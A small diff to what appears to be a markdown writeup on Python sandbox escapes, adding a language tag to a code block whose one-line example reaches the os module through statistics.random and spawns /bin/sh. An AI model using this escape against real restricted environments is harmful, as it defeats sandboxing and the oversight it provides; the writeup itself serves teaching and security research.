@@ -12,7 +12,7 @@ Python has **so many** ways to introspect, reflect, reload, import, execute unin
 
 Here's a pretty simple one:
 
-```
+```python
 import statistics
 statistics.random._os._execvpe("/bin/sh", [], {})
 ```
